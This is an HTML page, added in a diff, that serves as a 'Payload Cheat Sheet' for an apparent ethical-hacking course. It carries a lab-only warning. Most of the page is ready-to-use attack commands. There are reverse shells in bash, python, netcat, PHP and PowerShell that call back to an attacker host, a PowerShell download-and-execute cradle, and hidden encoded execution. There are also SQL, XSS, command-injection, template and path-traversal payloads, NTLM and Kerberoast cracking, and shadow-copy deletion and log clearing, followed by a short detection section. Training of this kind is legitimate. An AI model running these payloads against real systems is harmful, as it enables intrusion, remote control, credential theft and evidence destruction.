@@ -1,0 +1,188 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Payload Cheat Sheet · Ethical Edge</title>
+<meta name="description" content="Every payload and command in the course on one page — install commands for macOS and Windows, then the reverse-shell, injection, recon, cracking and PowerShell payloads with a short note on each. Lab use only.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Chakra+Petch:wght@500;600;700&family=IBM+Plex+Mono:wght@400;500;600&family=IBM+Plex+Sans:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="assets/report.css">
+</head>
+<body>
+<nav>
+  <div class="nav-in">
+    <a href="index.html" class="brand"><span class="mark">#</span>Ethical&nbsp;Edge</a>
+    <div class="nav-links">
+      <a href="index.html">← Course</a>
+      <a href="practice.html">The Range</a>
+      <a href="labs.html">Code Labs</a>
+      <button class="theme-btn" id="themeBtn" aria-label="Toggle theme">theme</button>
+    </div>
+  </div>
+</nav>
+
+<header class="hero">
+  <div class="wrap">
+    <div class="eyebrow">// Payload Playbook · Cheat Sheet</div>
+    <h1>The whole playbook on one page</h1>
+    <p class="standfirst">Every command and payload from the course, with the install steps up front and a one-line note on each. The <strong>commands sit in the dark boxes</strong>; the plain text around them says what each one does. Keep this open in a second tab while you work.</p>
+    <div class="meta"><span>⚡ Quick reference</span><span>💻 macOS + Windows</span><span>🛡 Detection included</span></div>
+  </div>
+</header>
+
+<main>
+<div class="wrap">
+
+<div class="warn"><span>⚖️</span><div><b>Lab only.</b> Every command here is for a target you own or are explicitly authorized to test: your own machine, a lab VM, <code>127.0.0.1</code>, or <code>scanme.nmap.org</code> (the one internet host Nmap licenses for scan practice). Firing any of this at a site you don't own is a crime. The realism is in understanding the chain, not pointing it at strangers.</div></div>
+
+<div class="callout"><span>🔤</span><div><b>Placeholders</b> — swap the CAPS word for your own value:
+<ul>
+  <li><code>TARGET</code> — the host/IP you're testing (lab VM, <code>127.0.0.1</code>, or <code>scanme.nmap.org</code>).</li>
+  <li><code>YOUR-IP</code> + <code>PORT</code> — your own machine (the listener); use <code>127.0.0.1</code> / <code>4444</code> in the lab.</li>
+  <li><code>SCRIPT.ps1</code> / <code>SCRIPT.elf</code> — the name of your script or output file.</li>
+  <li><code>WORDLIST</code> — path to a wordlist, e.g. <code>~/wordlists/rockyou.txt</code>.</li>
+  <li><code>HASHFILE</code> — the file holding the hash(es) you're cracking, e.g. <code>hashes.txt</code>.</li>
+</ul></div></div>
+
+<h2>Install the tools</h2>
+
+<p class="label">macOS (Apple Silicon or Intel)</p>
+<pre><span class="c"># 1. Homebrew, the package manager — skip if you already have brew</span>
+/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"
+<span class="c"># 2. all the course tools at once</span>
+brew install nmap ffuf gobuster netcat hashcat john-jumbo python@3.12 git
+<span class="c"># 3. python bcrypt (for the bcrypt cracking demo)</span>
+pip3 install bcrypt
+<span class="c"># 4. wordlists (not bundled with the tools)</span>
+mkdir -p ~/wordlists
+curl -fsSL -o ~/wordlists/rockyou.txt https://raw.githubusercontent.com/zacheller/rockyou/master/rockyou.txt
+curl -fsSL -o ~/wordlists/common.txt https://raw.githubusercontent.com/danielmiessler/SecLists/master/Discovery/Web-Content/common.txt</pre>
+<p>Or just run <code>setup-macos.sh</code> from the repo — it does all four steps and then runs the lab test suite to prove everything works.</p>
+
+<p class="label">Windows (run PowerShell as Administrator)</p>
+<pre><span class="c"># winget ships with Windows 10/11</span>
+winget install Insecure.Nmap          <span class="c"># nmap + ncat (your listener on Windows)</span>
+winget install Python.Python.3.12     <span class="c"># python3 + pip</span>
+winget install Git.Git                <span class="c"># git</span>
+<span class="c"># hashcat/john/ffuf/gobuster come from Chocolatey — install choco once:</span>
+Set-ExecutionPolicy Bypass -Scope Process -Force; iex ((New-Object Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))
+choco install -y hashcat john ffuf gobuster
+pip install bcrypt
+<span class="c"># wordlists</span>
+mkdir $HOME\wordlists
+curl.exe -L -o $HOME\wordlists\rockyou.txt https://raw.githubusercontent.com/zacheller/rockyou/master/rockyou.txt
+curl.exe -L -o $HOME\wordlists\common.txt https://raw.githubusercontent.com/danielmiessler/SecLists/master/Discovery/Web-Content/common.txt
+<span class="c"># optional: RSAT, only for the Get-ADUser / AD recon commands</span>
+Add-WindowsCapability -Online -Name Rsat.ActiveDirectory.DS-LDS.Tools~~~~0.0.1.0</pre>
+<p>Already built into Windows (nothing to install): PowerShell, <code>whoami</code>, <code>systeminfo</code>, <code>ipconfig</code>, <code>nltest</code>, <code>vssadmin</code>, <code>wevtutil</code>.</p>
+
+<h2>Reverse shells <span class="label" style="display:inline">P.1</span></h2>
+<p>Start a listener on your box, then run a payload on the target. Full walkthrough: <a href="payloads-reverse-shells.html">P.1</a>.</p>
+<p class="label">Listener (your machine)</p>
+<pre>nc -lvnp PORT                 <span class="c"># waits for the call-back; e.g. nc -lvnp 4444</span></pre>
+<p class="label">Payloads (run on the target)</p>
+<pre>bash -i &gt;&amp; /dev/tcp/YOUR-IP/PORT 0&gt;&amp;1          <span class="c"># classic bash; lab: /dev/tcp/127.0.0.1/4444</span></pre>
+<pre>python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("YOUR-IP",PORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
+<span class="c"># python fallback — when the target has no bash /dev/tcp</span></pre>
+<pre>rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2&gt;&amp;1 | nc YOUR-IP PORT &gt;/tmp/f
+<span class="c"># netcat + named pipe — when nc has no -e</span></pre>
+<pre>php -r '$s=fsockopen("YOUR-IP",PORT);exec("/bin/sh -i &lt;&amp;3 &gt;&amp;3 2&gt;&amp;3");'   <span class="c"># php reverse shell</span></pre>
+<p class="label">Make the shell usable, then (conceptual) package it</p>
+<pre>python3 -c 'import pty;pty.spawn("/bin/bash")'   <span class="c"># on the target: upgrade to a real terminal</span>
+stty raw -echo; fg                               <span class="c"># on your side, then press Enter</span>
+export TERM=xterm                                <span class="c"># back on the target</span></pre>
+<pre>msfvenom -p linux/x64/shell_reverse_tcp LHOST=YOUR-IP LPORT=PORT -f elf -o SCRIPT.elf
+<span class="c"># builds a reverse shell as a file — referenced for understanding only, not run in this course</span></pre>
+
+<h2>Injection <span class="label" style="display:inline">P.2 / 2.2</span></h2>
+<p>Paste each payload into the vulnerable field or URL. Full walkthrough: <a href="payloads-injection.html">P.2</a>.</p>
+<pre>' OR '1'='1                          <span class="c"># SQLi: WHERE clause always true, log in with no password</span>
+admin' --                            <span class="c"># SQLi: -- comments out the password check</span>
+x' UNION SELECT username, password FROM users --   <span class="c"># SQLi: dump the users table</span></pre>
+<pre>&lt;script&gt;alert(1)&lt;/script&gt;             <span class="c"># XSS: page runs attacker JavaScript</span>
+&lt;img src=x onerror=alert(1)&gt;          <span class="c"># XSS: no &lt;script&gt; tag, dodges basic filters</span></pre>
+<pre>127.0.0.1;id                         <span class="c"># command injection: ; runs a second command</span>
+$(id)                                <span class="c"># command injection: command substitution</span>
+`id`                                 <span class="c"># command injection: backtick form</span></pre>
+<pre>{"$ne": null}                        <span class="c"># NoSQL: "not equal null" matches any user</span>
+{"$gt": ""}                          <span class="c"># NoSQL: "greater than empty", same bypass</span></pre>
+<pre>{{7*7}}                              <span class="c"># SSTI: shows 49 if input is evaluated as template code</span>
+{{config.SECRET_KEY}}                <span class="c"># SSTI: leak the app's secret key</span></pre>
+<pre>../secret.txt                        <span class="c"># path traversal: climb out of the intended folder</span>
+../../etc/passwd                     <span class="c"># path traversal: read the system user list</span>
+..%2fsecret.txt                      <span class="c"># path traversal: URL-encoded ../ to dodge filters</span></pre>
+<pre>http://127.0.0.1/admin               <span class="c"># SSRF: make the server fetch its own internal page</span></pre>
+<p class="label">Fired with curl at the lab app (swap TARGET for your lab host)</p>
+<pre>curl "http://TARGET:5000/login?user=admin&amp;pw=' OR '1'='1"       <span class="c"># SQLi bypass</span>
+curl "http://TARGET:5000/hello?name=&lt;script&gt;alert(1)&lt;/script&gt;"   <span class="c"># reflected XSS</span>
+curl "http://TARGET:5000/ping?host=127.0.0.1;id"                <span class="c"># command injection</span></pre>
+
+<h2>Recon <span class="label" style="display:inline">P.3</span></h2>
+<p>Map the target first. <code>TARGET</code> = your lab VM or <code>scanme.nmap.org</code>. Full walkthrough: <a href="payloads-recon.html">P.3</a>.</p>
+<pre>nmap -sV -sC TARGET                          <span class="c"># open ports, versions (-sV), default scripts (-sC)</span>
+nmap --script vuln TARGET                    <span class="c"># run vulnerability-check scripts</span>
+nmap --script http-enum -p80 TARGET          <span class="c"># find interesting web paths</span>
+nmap --script "smb-*" -p445 TARGET           <span class="c"># enumerate Windows file sharing (own lab host)</span>
+nmap --script ssl-enum-ciphers -p443 TARGET  <span class="c"># grade the TLS config</span></pre>
+<pre>python3 -m http.server 8000                  <span class="c"># throwaway target to practice the scanners on</span>
+ffuf -u http://TARGET:8000/FUZZ -w WORDLIST  <span class="c"># dir brute-force: FUZZ = each wordlist line</span>
+gobuster dir -u http://TARGET:8000 -w WORDLIST -x php,txt,zip   <span class="c"># same, also tries .php/.txt/.zip</span></pre>
+
+<h2>Password cracking <span class="label" style="display:inline">P.4 / 1.3</span></h2>
+<p>Guess the password behind a hash. Make your own hashes to practice. Full walkthrough: <a href="payloads-cracking.html">P.4</a>.</p>
+<pre>printf 'autumn2024' | md5 -q &gt; HASHFILE                 <span class="c"># make a test MD5 hash (macOS)</span>
+printf 'autumn2024' | md5sum | cut -d' ' -f1 &gt; HASHFILE <span class="c"># same on Linux/Kali</span></pre>
+<pre>hashcat -m 0 -a 0 HASHFILE WORDLIST                     <span class="c"># MD5 (-m 0), dictionary (-a 0)</span>
+hashcat -m 0 -a 0 HASHFILE WORDLIST -r $(brew --prefix)/share/hashcat/rules/best64.rule
+<span class="c"># dictionary + rules that mutate words (Password -&gt; P@ssw0rd!) — the workhorse</span>
+hashcat -m 0 -a 3 HASHFILE '?l?l?l?l?l?l?d?d?d?d'        <span class="c"># mask (-a 3): 6 lowercase + 4 digits</span>
+hashcat -m 1000 HASHFILE WORDLIST -r best64.rule         <span class="c"># Windows NTLM hashes (-m 1000)</span>
+hashcat -m 13100 HASHFILE WORDLIST                       <span class="c"># Kerberoast tickets (-m 13100)</span>
+hashcat -m 3200 -a 0 HASHFILE WORDLIST                   <span class="c"># bcrypt (-m 3200) — feel how slow it is</span></pre>
+<pre>john --format=raw-md5 HASHFILE                           <span class="c"># john: auto wordlist + rules</span>
+john --format=raw-md5 --wordlist=WORDLIST --rules HASHFILE
+john --show --format=raw-md5 HASHFILE                    <span class="c"># print what cracked</span></pre>
+<pre>python3 -c 'import bcrypt;print(bcrypt.hashpw(b"autumn2024",bcrypt.gensalt()).decode())'
+<span class="c"># make a bcrypt hash to practice against (needs: pip install bcrypt)</span></pre>
+
+<h2>Windows / PowerShell</h2>
+<p>Same chain, Windows flavour. Run only on a throwaway Windows lab VM.</p>
+<pre>whoami /all                                  <span class="c"># your user, groups, privileges (privesc leads)</span>
+systeminfo                                   <span class="c"># OS + patch level -&gt; which bugs apply</span>
+Get-LocalUser; Get-LocalGroupMember Administrators   <span class="c"># local accounts and admins</span>
+ipconfig /all; Get-NetTCPConnection -State Listen    <span class="c"># network + listening ports</span>
+nltest /dclist:DOMAIN                        <span class="c"># find domain controllers (swap DOMAIN, e.g. lab.local)</span>
+Get-ADUser -Filter * -Properties * | select SamAccountName,MemberOf   <span class="c"># AD users (needs RSAT)</span></pre>
+<pre>$c=New-Object Net.Sockets.TCPClient('YOUR-IP',PORT);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$sb=(iex $d 2&gt;&amp;1|Out-String);$sb2=$sb+'PS '+(pwd).Path+'&gt; ';$sr=([Text.Encoding]::ASCII).GetBytes($sb2);$s.Write($sr,0,$sr.Length);$s.Flush()}
+<span class="c"># PowerShell reverse shell (one line) — Windows version of the bash /dev/tcp payload</span></pre>
+<pre>IEX (New-Object Net.WebClient).DownloadString('http://YOUR-IP:8000/SCRIPT.ps1')
+<span class="c"># "download cradle": pull SCRIPT.ps1 from your lab server and run it in memory</span>
+powershell -nop -w hidden -enc BASE64        <span class="c"># run a base64-encoded command hidden (obfuscation)</span></pre>
+<pre>vssadmin delete shadows /all                 <span class="c"># deletes backup shadow copies — a ransomware precursor (shown to detect)</span>
+wevtutil cl Security                         <span class="c"># clears the Security event log — covering tracks (ship logs off-box)</span></pre>
+
+<h2>Detection <span class="label" style="display:inline">blue team</span></h2>
+<p>Spot the attacks above on your own box.</p>
+<pre>grep -E "('|union|select|&lt;script|onerror|;|\$\(|\|)" LOGFILE
+<span class="c"># scan a web log (LOGFILE, e.g. access.log) for injection/XSS signatures</span>
+lsof -i -nP | grep -E 'bash|python|nc|sh '   <span class="c"># a shell holding a network socket = possible reverse shell</span>
+ps -ef | grep -E 'dev/tcp|pty.spawn|-i'      <span class="c"># reverse-shell fingerprints in the process list</span>
+python3 -m http.server 8000 2&gt;&amp;1 | grep -E " 404 | 403 "   <span class="c"># burst of 404/403 from one IP = fuzzing</span></pre>
+<p><b>Windows:</b> enable <strong>Script Block Logging</strong> (Event ID 4104 — decodes <code>-enc</code>/<code>IEX</code>), keep <strong>AMSI + Defender</strong> on, and watch for processes reading <strong>LSASS</strong>. Lock it down with Constrained Language Mode, WDAC/AppLocker, and Credential Guard.</p>
+
+<div class="callout"><span>🧠</span><div><b>These are the pieces, not the plan.</b> To see how they chain into a real engagement (recon → access → shell → escalate → objective), read <a href="https://github.com/koderninja/white-hat-course/blob/main/PAYLOADS.md" target="_blank" rel="noopener">PAYLOADS.md</a> in the repo, and the P.1–P.4 lessons for the full decode of each.</div></div>
+
+<div class="backlinks">
+  <a href="index.html#payloads">← Back to the Payload Playbook</a>
+  <a href="payloads-reverse-shells.html">Start with P.1 →</a>
+</div>
+
+</div>
+</main>
+<footer><div>Payload Playbook · Cheat Sheet · part of the <a href="index.html">Ethical Edge</a> course.</div></footer>
+<script src="assets/theme.js"></script>
+<script src="assets/progress.js"></script>
+</body>
+</html>
